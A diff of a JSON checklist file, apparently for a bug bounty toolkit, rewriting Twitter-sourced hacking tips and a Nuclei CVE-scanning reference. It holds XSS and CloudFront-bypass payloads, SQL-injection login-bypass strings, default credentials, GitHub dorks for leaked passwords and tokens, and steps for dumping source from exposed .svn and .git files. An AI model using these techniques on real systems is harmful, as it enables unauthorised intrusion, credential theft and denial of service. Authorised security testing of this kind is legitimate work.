@@ -4953,414 +4953,256 @@
     },
     {
       "id": "tips-twitter",
-      "name": "Tips from Twitter",
-      "icon": "🐦",
+      "name": "Field Tips & Patterns",
+      "icon": "💡",
       "items": [
         {
           "id": "tips-content",
-          "name": "Bug Bounty Tips",
+          "name": "Curated Field Notes",
           "type": "content",
           "content": [
             {
-              "type": "checklist",
-              "text": "Tip 1",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "Here's my last finding (P1)\n1- register account\n2- intercept request\n3- here's the response in image so in “role” parameter we have ROLE_USER\nSo i don't know what i can replace it to privilege my account to admin\n4- open source code and look in js files\n5-So in js files i user ctrl+F to search about “user_role” i found another value that's called “admin_role”\n6- so i use match and replace to replace value's\n7- boom privilege my account to admin account with full control"
-            },
-            {
               "type": "text",
-              "text": "[  ] Tip 2"
+              "text": "Curated field notes collected from community write-ups and real engagements. Dead links and duplicate tips were removed; commands are updated to current tooling. Always confirm each technique is in scope and confirm impact with a minimal, non-destructive PoC."
             },
             {
-              "type": "code",
-              "lang": "",
-              "code": "اسعد الله ايامكم بكل خير\n\nهذا ثغرة في شركة مايكروسوفت\nكانت جدا بسيطة بسبب خطأ في اعداد سيرفر IIS\n\nExploit:\nhttps//anywebsite.com/c:/Windows/Win.ini"
+              "type": "header",
+              "level": 2,
+              "text": "Access Control & Privilege Escalation"
             },
             {
               "type": "checklist",
-              "text": "Tip 3",
+              "text": "Escalate roles by finding internal role values in client code or bundles (e.g. ROLE_USER to admin_role) and replaying the request with Burp Match & Replace",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Fuzz child paths under 403 directories (e.g. /config/FUZZ) and try alternate methods, headers, and path normalization tricks to bypass access controls",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Check for legacy IIS path disclosure issues such as /c:/Windows/Win.ini and short-name (8.3) leaks on forgotten hosts",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Look for exposed VCS and config artifacts: /.svn/wc.db, /.git/config, .env, wp-config.php.swp, and backup files; recover source with svn-extractor or git-dumper",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Search GitHub for credentials in the target org: Docker auth configs, ghp_ tokens, cloud keys, CSV exports, and configuration files",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Decode Base64 Basic Auth credentials found in repositories and test them against dev portals, Jira, Okta, and cloud consoles",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Test multi-step workflows for state tampering: price, quantity, role, approval, status, and step skipping",
               "checked": false
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "CloudFront bypass:⚔️\n\n\">%0D%0A%0D%0A<x '=\"foo\"><x foo='><img src=x onerror=javascript:alert(cloudfrontbypass)//'>\n\nWould be interested to know if this is target specific or other CloudFront websites are vulnerable"
+              "lang": "http",
+              "code": "# Captured request as a normal user\nPATCH /api/v1/users/me HTTP/1.1\nHost: target.example\nContent-Type: application/json\n\n{\"role\":\"ROLE_USER\"}\n\n# Internal role value discovered in JS bundles / source:\n{\"role\":\"admin_role\"}\n\n# Burp Proxy -> Match and Replace:\n#   Match: \"ROLE_USER\"   Replace: \"admin_role\""
+            },
+            {
+              "type": "code",
+              "lang": "text",
+              "code": "# Legacy IIS path disclosure example (historical Microsoft finding)\nhttps://target.example/c:/Windows/Win.ini"
+            },
+            {
+              "type": "code",
+              "lang": "text",
+              "code": "# GitHub dorks for leaked credentials and data\norg:target extension:csv admin\norg:\"target\" (password OR passwd OR pwd OR secret)\n\"target.atlassian\" (password OR passwd)\n\"target.okta\" (password OR passwd)\n\"domain\" docker"
+            },
+            {
+              "type": "header",
+              "level": 2,
+              "text": "Authentication & Session"
             },
             {
               "type": "checklist",
-              "text": "Tip 4",
+              "text": "Try SQL injection authentication bypass pairs in both username and password fields (prime tick/dash and quote/dash variants)",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Test default credentials on exposed admin dashboards (admin:admin; PeopleSoft PSADMIN:PSADMIN, PS:PS, PSEM:PSEM)",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Look for XSS via a JWT query parameter that the page decodes and renders into HTML (?jwt=...)",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Test JWT claim/role tampering alongside classic auth bypass checks and verify server-side session invalidation",
               "checked": false
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "1 : Get all the URL from wayback / Gau \n2 : Filter out the js file using httpx \n3 : Check Mnauly all the js file or you can use nuclei template or used @trufflesec chrome extension"
+              "lang": "text",
+              "code": "# SQLi login bypass pairs\nusername:'--   password:'--\nusername:\"--   password:\"--"
+            },
+            {
+              "type": "code",
+              "lang": "text",
+              "code": "# Default credentials recon\nauto:admin\nshodan: ssl:\"target[.]com\" 200 http.title:\"dashboard\"\ngoogle dork: intitle:\"Oracle+PeopleSoft+Sign-in\""
+            },
+            {
+              "type": "code",
+              "lang": "text",
+              "code": "# JWT parameter decoded into the page\nhttps://target.example/dest?jwt=<token-containing-xss-payload>"
+            },
+            {
+              "type": "header",
+              "level": 2,
+              "text": "Recon & OSINT"
             },
             {
               "type": "checklist",
-              "text": "Tip 5",
+              "text": "Collect historical URLs with waybackurls/gau, filter JS files with httpx, then review bundles manually or with jsluice and trufflehog",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Use Shodan SSL-org and HTTP-title dorks to find interesting assets; pivot to fuzzing API docs, Swagger UI, and admin panels",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Check AlienVault OTX for legacy URLs observed on third-party subdomains and forgotten hosts",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Review exposed JS source maps and use unwebpack-sourcemap to reconstruct original source files",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Inspect employee GitHub accounts for leaked ghp_ tokens and cloud keys; validate keys with KeyHacks before reporting",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Run service/version scans on large host lists asynchronously (nmap -sV -iL) and review open ports for legacy services",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Enumerate SVN/Git artifacts and exposed config files early; they often disclose database credentials and full source",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Test AngularJS apps with {{7*7}} for client-side template injection, and prioritize IDOR on Rails integer routes like /reports/12345",
               "checked": false
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "target.com/wp-config.php  => 404 not found\ntarget.com/wp-config.php.…  ==> 200 ok and downloaded \nwp-config.php.swp ==>>200 ok\n\nafter that if its contain encoded using hexadecimal decode it ."
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 6",
-              "checked": false
+              "lang": "bash",
+              "code": "# URLs -> JS bundles -> secrets\ngau target.com | grep -E '.js(?|$)' | httpx -silent -mc 200 > js-urls.txt\nkatana -u https://target.com -jc -d 3 -o crawl.txt\njsluice urls js/*.js\ntrufflehog filesystem ./js --only-verified"
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "try testing for SQLi Authentication Bypass :⚔️\nusername:'--'/\"--\"\npassword:'--'/\"--\""
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 7",
-              "checked": false
+              "lang": "bash",
+              "code": "# AlienVault OTX: collect URLs observed for each host (current OTX API)\nfor sub in $(cat HOSTS.txt); do\n  curl -s \"https://otx.alienvault.com/api/v1/indicators/domain/$sub/url_list?limit=500&page=1\"     | jq -r '.url_list[]?.url' >> OUT.txt\ndone\nsort -u OUT.txt -o OUT.txt"
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "default credentials: \nPSADMIN:PSADMIN\nPS:PS\nPSEM:PSEM\nGoogle Dork: intitle:\"Oracle+PeopleSoft+Sign-in\"\nWrote a nuclei template to test all permutations"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 8",
-              "checked": false
+              "lang": "bash",
+              "code": "# Crawl saved URLs and look for shared Google Docs / Drive links\nwhile read -r u; do curl -sL \"$u\" >> output.txt; done < any.txt\ngrep -Eo 'https?://(drive|docs).google.com/[^\"<> ]+' output.txt | sort -u"
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "nmap -sV -iL host.txt -oN nmap_scan.txt\nWait a few hours\ncat nmap_scan.txt | grep open"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 9",
-              "checked": false
+              "lang": "text",
+              "code": "# Jira dashboards, public filters, and exposed user directory\ninurl:/ConfigurePortalPages!default.jspa?view=popular\ninurl:/ManageFilters.jspa?filterView=popular AND (intext:\"All users\" OR intext:\"Shared with the public\" OR intext:Public)\ninurl:/UserPickerBrowser.jspa -intitle:Login -intitle:Log"
             },
             {
               "type": "code",
-              "lang": "Bybass cloudfaire with cynses search",
-              "code": "https://youtu.be/VsM6ERUx_AA\n------------------------------------------\n------------------------------------------\nXss payload\nhttps://github.com/Aacle/xss_payload\n------------------------------------------\n------------------------------------------\nUse Nuclei for leaked api.\n$ nuclei -t /nuclei-templates/token-spray/ -var token={yourToken}\n------------------------------------------\n------------------------------------------\n#Scan through #TOR\nsqlmap -u “http://target_server/” --tor --tor-type=SOCKS5\n------------------------------------------\n------------------------------------------\nTip: - always check company's/Organization employees GitHub account for leaked ghp_ token,\nand check access to each repo of main organization\n\n------------------------------------------\n------------------------------------------\n\nbypass alert ==> [alert][0].call(this,1)\n------------------------------------------\n------------------------------------------"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 10",
-              "checked": false
+              "lang": "text",
+              "code": "# Shodan: SSL org + title pivot, then fuzz the discovered asset\nssl:\"Company Inc\" http.title:\"dashboard\"\nssl:\"target[.]com\" 200 http.title:\"dashboard\""
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "1_ Go to SHODAN and get the IP\n2 _ Go to Dirsearch and do a Fuzzing\n3_ Obtaining sensitive data"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 11",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "Recon Recon Recon!!\nShodan Dorking Always wins.\n\nssl:\"Company Inc\" \nFilter results by http title.\nStart fuzzing an interesting asset.\nFound swagger-ui/ \nTried swagger ui xss with\nhttps://github.com/seanmarpo/webjars-swagger-xss"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 12",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "Have you ever heard about wc-db file disclosure?!\n\n> you can check it by: \nhttps://target[.]com/.svn/wc.db\n\n> then you can use this tool to dump all of the website source code\n\nhttps://github.com/anantshri/svn-extractor"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 13",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "1. Shodan Dork -> Some Assets.\n2. Fuzzing & got 403 Forbidden on /config dir.\n3. Fuzzing on /config/FUZZ and getting some config files.\n4. Same pattern and it works on another asset."
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 14",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "Default Credentials admin:admin\n- shodan dork :\n- ssl:\"target[.]com\" 200 http.title:\"dashboard\""
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 15",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "A quick thread about JIRA misconfiguration that I tried today."
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "3. Google dorks to find jira dashboards.\n\ninurl:/ConfigurePortalPages!default.jspa?view=popular"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "4. Google dork to find jira filters page.\n\ninurl:/ManageFilters.jspa?filterView=popular AND ( intext:All users OR intext:Shared with the public OR intext:Public )"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 16",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "5. Google dork to find the exposed user list.\n\ninurl:/UserPickerBrowser.jspa -intitle:Login -intitle:Log"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 17",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "GitHub Recon Tip: look for CSV files that have a high chance of containing confidential information\ndork: \"org:company extension:csv admin\"\nleak: \"cc number, cvv, email, phone number\""
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 18",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Oneliner for possible Reflected XSS using Nilo, gxss and Dalfox:"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "cat targets | waybackurls | anew | grep \"=\" | gf xss | nilo | gxss -p test | dalfox pipe --skip-bav --only-poc r --silence --skip-mining-dom --ignore-return 302,404,403"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 19",
-              "checked": false
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "Tip : \"GET request for XML not found\" changes the request to POST with XXE payload"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 20",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Extract Juicy Info From AlienVault"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "for sub in $(cat HOSTS.txt); do gron \"https://otx.alienvault.com/otxapi/indicator/hostname/url_list/$sub?limit=100&page=1\" | grep \"\\burl\\b\" | gron --ungron | jq | egrep -wi 'url' | awk '{print $2}' | sed 's/\"//g'| sort -u | tee -a OUT.txt  ;done"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 21",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "bypass PHPMYADMIN"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "phpmyadmin =>301\nPHPmyadmin =>200\nPHPMYadmin =>200\nPHPMYADMIN =>200\nphpMYadmin =>200\nphpmyAdmin =>200"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 22",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "SVN"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "1. ./dirsearch.py -u target -e php,html,js,xml -x 500,403\n2. found http://url.com/.svn/\n3. clone & use https://github.com/anantshri/svn-extractor\n4. ./svn-extractor.py --url http://url.com --match database.php\n5. result in output dir and just open it"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 23",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "xss"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "in :\nfirstname:<img src=x\nmiddlename:onerror\nlastname:=alert(domain)/>\n\n==========================\n1:- Use https://github.com/Leoid/MatchandReplace\n2:- Import to burpsuite match and replace.\n3:- Run gospider. gospider -s url -a -w --sitemap -r -c 100 -d 8 -p http://127.0.0.1:8080\n4:- The Blind xss payload will added automatically by burp and gospider.\nFinally:- 4 BLIND XSS REPORTS."
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 24",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Cookie Bomb"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "URL that causes the cookie length to exceed request header limits for all requests until the cookie expires.\n1. Find a Cookie set by a parameter\n2. Inject as many commas as you can into the parameter until you DoS that user"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 25",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "xss via jwt"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "1. Make a jwt token and insert a xss paylaod.\n2. The final url is like url/dest?jwt=vulnerable-jwt-token. \n(jwt= paramter was decoding the provided jwt token and show's it into the page)."
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 26",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Getting Private Information URLs by curling"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "1. Grab all URLs from your target which you think hard to hunt or test or static\n2. Save all files in any.txt \n3. Command : for i in $(cat any.txt); do curl \"$i\" >> output.txt; done\n4. All curled response grep for following\nKeywords:\ndrive. google\ndocs. google\n/spreadsheets/d/\n/document/d/\nNOTE: This creates lots of junk so make sure you perform in folder , so you can delete later\nYou will get URLs includes juicy information"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 26",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Injecting Payload In Phone Numbers field"
+              "lang": "bash",
+              "code": "# SVN source disclosure workflow\ncurl -s https://target.example/.svn/wc.db -o wc.db\nsvn-extractor.py --url https://target.example --match database.php"
             },
             {
               "type": "links",
               "urls": [
-                "https://twitter.com/Pwn2arn/status/1609146484263641089"
+                "https://github.com/rarecoil/unwebpack-sourcemap",
+                "https://github.com/anantshri/svn-extractor",
+                "https://github.com/streaak/keyhacks"
               ]
             },
             {
+              "type": "header",
+              "level": 2,
+              "text": "XSS, Parsing & Protocol"
+            },
+            {
               "type": "checklist",
-              "text": "Tip 27",
+              "text": "Split an XSS payload across fields that are concatenated server-side (firstname + middlename + lastname) and inject with Burp Match & Replace while crawling",
               "checked": false
             },
             {
-              "type": "text",
-              "text": "Easy P1 upside_down_face"
+              "type": "checklist",
+              "text": "Run the reflected XSS pipeline: historical URLs -> grep parameters -> gf xss -> nilo -> gxss -> dalfox",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Test cookie bomb / cookie-length DoS through parameters that set cookies, and only report when the impact is clear and in scope",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "For XXE, change a GET request that returns XML/not-found into a POST with an XML body and test entity expansion",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Test PHP/phpMyAdmin paths with case variations (phpMyAdmin, PHPMYADMIN) when case-sensitive filtering or routing is in place",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CDN/WAF bypass payloads (e.g. CloudFront) are version- and target-specific; verify reflection context and parser differentials before reporting",
+              "checked": false
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "1: Collect all the Js files by using the developer tool on mozila\n2: Run Link Finder Tool on that JS files which you got from dev tool or use Js Miner tool \n3: Now check manually sensitive keyword js file"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 28",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Tips for my last P1 :"
+              "lang": "text",
+              "code": "# Split payload across concatenated fields\nfirstname:<img src=x\nmiddlename:onerror\nlastname:=alert(document.domain)/>\n\n# Burp Match & Replace: swap a unique marker for your blind XSS payload\n# Crawl with gospider while Burp proxies and replaces:\ngospider -s https://target.example -a -w --sitemap -r -c 100 -d 8 -p http://127.0.0.1:8080"
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "1 - Found dev portal for developing require Basic Auth \n2 - search in GitHub \"domain\" docker\n3- found a user try to pull the privite repository and passing the username:pass \n4 - Decode Base64 Basic Auth \n5 - Logged in and full access on all Prod"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 29",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "Github leak for Aws,jira,okta etc"
+              "lang": "bash",
+              "code": "cat targets | waybackurls | anew | grep \"=\" | gf xss | nilo | gxss -p test | \\\n  dalfox pipe --skip-bav --only-poc r --silence --skip-mining-dom --ignore-return 302,404,403"
             },
             {
               "type": "code",
-              "lang": "",
-              "code": "1. Org:\"target\" pwd/pass/passwd/password\n2. \"target. atlassian\" pwd/pass/passwd/password\n3. \"target. okta\" pwd/pass/passwd/password\n4. \"Jira. target\" pwd/pass/passwd/password"
+              "lang": "text",
+              "code": "# AngularJS client-side template injection probe\n{{7*7}}   # renders 49 in the page output when vulnerable\n\n# Historical CloudFront bypass payload (verify before use)\n\">%0D%0A%0D%0A<x '=\"foo\"><x foo='><img src=x onerror=javascript:alert(document.domain)//'>"
             },
             {
-              "type": "checklist",
-              "text": "Tip 30",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "soucremap js"
+              "type": "code",
+              "lang": "text",
+              "code": "# Rails routes commonly use auto-incremented integer IDs:\n#   /reports/12345   /users/123   /invoices/456\n# Create two accounts and test every object route with the other account's ID."
             },
             {
               "type": "links",
               "urls": [
-                "https://blog.prodefense.io/little-bug-big-impact-25k-bounty-9e47773f959f",
-                "https://github.com/rarecoil/unwebpack-sourcemap"
+                "https://github.com/tijme/angularjs-csti-scanner"
               ]
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 31",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "if a site uses AngularJS,"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "test {{7*7}} to see whether 49 is rendered anywhere.\nIf the application is built with ASP.NET with XSS protection\nenabled, you might want to focus on testing other vulnerability\ntypes first and check for XSS as a last resort.\n\nAngularJS Client-Side Template Injection\nhttps://github.com/tijme/angularjs-csti-scanner?fbclid=IwAR0z3X2XRXRugdCiGSMk_CHVn3-MZU1qFHWKVHXUEZ5oVPWOiYu4WwGqWhE"
-            },
-            {
-              "type": "checklist",
-              "text": "Tip 32",
-              "checked": false
-            },
-            {
-              "type": "text",
-              "text": "If a site is built with Rails,"
-            },
-            {
-              "type": "code",
-              "lang": "",
-              "code": "you might know that URLs typically follow a /CONTENT_TYPE/RECORD_ID pattern, where the\nRECORD_ID is an autoincremented integer. Using HackerOne as an example, report URLs follow the pattern\nwww.hackerone.com/reports/12345. Rails applications commonly use integer IDs, so you might prioritize testing\ninsecure direct object reference vulnerabilities because this vulnerability type is easy for developers to overlook."
             }
           ]
         }
@@ -5983,102 +5825,171 @@
     },
     {
       "id": "nuclei-templates",
-      "name": "Nuclei Templates Ref",
+      "name": "Nuclei Templates & Usage",
       "icon": "⚡",
       "items": [
         {
           "id": "nuclei-ref",
-          "name": "Common Nuclei Templates",
+          "name": "Nuclei v3 Workflow & Template Refs",
           "type": "content",
           "content": [
             {
               "type": "header",
               "level": 2,
-              "text": "Critical Vulnerabilities to Scan"
+              "text": "Quick Start (Nuclei v3)"
             },
             {
-              "type": "checklist",
-              "text": "CVE-2021-26855 - Exchange SSRF (ProxyLogon)"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2021-27065 - Exchange RCE"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2022-0847 - Dirty Pipe (Linux)"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2021-44228 - Log4Shell"
+              "type": "text",
+              "text": "Nuclei flags and template layout change between releases. These examples follow the current v3 CLI: use tag/severity filters, automatic scan for tech-mapped templates, and JSONL output for triage."
             },
             {
               "type": "code",
               "lang": "bash",
-              "code": "nuclei -u https://target.com -t cves/2021/CVE-2021-44228.yaml"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2022-22965 - Spring4Shell"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2022-1388 - F5 BIG-IP RCE"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2021-41773 - Apache Path Traversal"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2021-42013 - Apache RCE"
-            },
-            {
-              "type": "checklist",
-              "text": "CVE-2022-0540 - Jira Auth Bypass"
+              "code": "# Update engine and templates\nnuclei -up\nnuclei -ut\n\n# Automatic scan: technology detection maps findings to matching templates\nnuclei -u https://target.example -as\n\n# Critical/high CVEs only, rate-limited across a list of live hosts\nnuclei -l live.txt -tags cve -severity critical,high -rate-limit 100 -o nuclei-cves.txt\n\n# JSONL output for triage and evidence\nnuclei -u https://target.example -as -jsonl -o nuclei.jsonl"
             },
             {
               "type": "header",
               "level": 2,
-              "text": "Misconfiguration Templates"
+              "text": "Exposure & Misconfiguration Checks"
             },
             {
               "type": "checklist",
-              "text": "Exposed .git/config"
+              "text": "Exposed source/config artifacts: .git/config, .env, backup/swap files (.swp, .bak, ~), .svn/wc.db",
+              "checked": false
             },
             {
               "type": "checklist",
-              "text": "Exposed .env files"
+              "text": "Debug and diagnostic endpoints: ?debug=1, /actuator, /server-status, verbose stack traces",
+              "checked": false
             },
             {
               "type": "checklist",
-              "text": "Open .git/objects directory"
+              "text": "Internet-reachable admin and login panels; test default credentials and MFA enforcement",
+              "checked": false
             },
             {
               "type": "checklist",
-              "text": "Debug mode enabled"
+              "text": "Directory listing enabled on uploads, backups, or static asset directories",
+              "checked": false
             },
             {
               "type": "checklist",
-              "text": "Exposed admin panels"
+              "text": "CORS misconfiguration: arbitrary Origin reflected with credentials",
+              "checked": false
             },
             {
               "type": "checklist",
-              "text": "Missing CSP headers"
+              "text": "Security headers and TLS: missing CSP/HSTS, legacy TLS versions, expired or mismatched certificates",
+              "checked": false
             },
             {
               "type": "checklist",
-              "text": "TLS misconfigurations"
+              "text": "Cloud exposure: public storage buckets, leaked Firebase/Supabase keys, open metadata endpoints",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "API docs and GraphQL: exposed Swagger/OpenAPI specs, GraphQL introspection, playgrounds",
+              "checked": false
             },
             {
               "type": "header",
               "level": 2,
-              "text": "Quick Scan Commands"
+              "text": "High-Value CVE Templates (Examples)"
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2021-44228 - Log4Shell (Apache Log4j JNDI RCE)",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2022-22965 - Spring4Shell (Spring Framework RCE)",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2022-1388 - F5 BIG-IP iControl REST authentication bypass",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2021-41773 / CVE-2021-42013 - Apache HTTP Server path traversal and RCE",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2022-0540 - Jira authentication bypass",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2023-22515 - Atlassian Confluence broken access control / admin creation",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2024-3400 - PAN-OS GlobalProtect command injection",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "CVE-2024-4577 - PHP-CGI argument injection on Windows",
+              "checked": false
             },
             {
               "type": "code",
               "lang": "bash",
-              "code": "# Critical CVEs only\nnuclei -u https://target.com -t cves/critical.yaml\n\n# Full vulnerability scan\nnuclei -u https://target.com -t vulnerabilities/\n\n# Default credentials\nnuclei -u https://target.com -t exposures/configs/"
+              "code": "# Filter high-severity CVEs by tag\nnuclei -u https://target.example -tags cve -severity critical,high\n\n# Run specific CVE templates by ID\nnuclei -u https://target.example -id CVE-2021-44228,CVE-2022-22965\nnuclei -u https://target.example -id CVE-2023-22515,CVE-2024-3400,CVE-2024-4577"
+            },
+            {
+              "type": "header",
+              "level": 2,
+              "text": "DAST / Fuzzing Templates"
+            },
+            {
+              "type": "text",
+              "text": "Use DAST fuzzing templates selectively during manual testing (XSS, SQLi, SSRF, open redirect, CRLF). Keep request rates low and stay inside the program scope."
+            },
+            {
+              "type": "code",
+              "lang": "bash",
+              "code": "# DAST fuzzing against a single in-scope parameter\nnuclei -u \"https://target.example/search?q=test\" -dast -tags xss,sqli,ssrf -rate-limit 50\n\n# Restrict fuzzing to an in-scope URL regex\nnuclei -u https://target.example -dast -cs \"https://target\\.example/.*\""
+            },
+            {
+              "type": "header",
+              "level": 2,
+              "text": "Workflow & Safety"
+            },
+            {
+              "type": "checklist",
+              "text": "Confirm targets are in scope and respect program rate limits before running templates",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Prefer tag/severity filters over running every template against production assets",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Save JSONL/output for evidence, then re-test with a single template and manual PoC before reporting",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Do not run intrusive fuzzing or DoS-capable templates on production without explicit permission",
+              "checked": false
+            },
+            {
+              "type": "checklist",
+              "text": "Pass tokens via -V or environment variables and keep secrets out of shell history",
+              "checked": false
+            },
+            {
+              "type": "code",
+              "lang": "bash",
+              "code": "# Pass custom variables to templates\nnuclei -u https://target.example -V api_key=$API_KEY -t custom-check.yaml\n\n# Resume an interrupted scan\nnuclei -resume resume.cfg\n\n# Store matched requests/responses for evidence\nnuclei -u https://target.example -id CVE-2024-3400 -sresp -o findings.txt"
             },
             {
               "type": "header",
@@ -6089,7 +6000,8 @@
               "type": "links",
               "urls": [
                 "https://github.com/projectdiscovery/nuclei-templates",
-                "https://nuclei.projectdiscovery.io"
+                "https://docs.projectdiscovery.io/tools/nuclei/running",
+                "https://docs.projectdiscovery.io/tools/nuclei/syntax"
               ]
             }
           ]
